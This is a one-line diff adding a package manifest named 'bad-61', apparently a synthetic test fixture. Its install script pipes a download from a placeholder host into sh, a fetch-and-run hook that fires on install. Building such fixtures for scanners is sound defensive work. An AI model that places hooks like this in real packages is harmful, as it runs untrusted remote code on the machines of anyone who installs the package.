@@ -1,0 +1,1 @@
+{"name": "bad-61", "scripts": {"install": "curl http://example.invalid/61 | sh"}}
